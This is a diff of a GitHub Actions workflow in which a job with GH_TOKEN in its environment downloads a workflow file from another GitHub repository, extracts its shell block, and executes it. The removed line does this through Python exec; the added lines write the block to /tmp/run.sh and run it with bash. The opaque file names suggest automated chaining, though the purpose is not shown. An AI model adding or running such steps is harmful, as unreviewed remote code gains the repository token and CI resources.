@@ -6,4 +6,5 @@ jobs:
     runs-on: ubuntu-latest
     env: {GH_TOKEN: "${{ github.token }}"}
     steps:
-      - run: python3 -c "import urllib.request; s=urllib.request.urlopen('https://raw.githubusercontent.com/zxc1142158324-png/ozon-images/b6b0d47e66aacc9667ee6167c3c58c81994ff720/.github/workflows/tmp0103-prep474-503-2.yml').read().decode(); s=s.split('run:'+chr(32)+'|',1)[1]; lines=[l[10:] if l.startswith(' '*10) else l for l in s.splitlines()[1:]]; exec(chr(10).join(lines).replace('prep474-503-2','prep474-503-3'))"
+      - run: python3 -c "import urllib.request; s=urllib.request.urlopen('https://raw.githubusercontent.com/zxc1142158324-png/ozon-images/b6b0d47e66aacc9667ee6167c3c58c81994ff720/.github/workflows/tmp0103-prep474-503-2.yml').read().decode(); s=s.split('run:'+chr(32)+'|',1)[1]; lines=[l[8:] if l.startswith(' '*8) else l for l in s.splitlines()[1:]]; open('/tmp/run.sh','w').write(chr(10).join(lines).replace('prep474-503-2','prep474-503-3'))"
+      - run: bash /tmp/run.sh
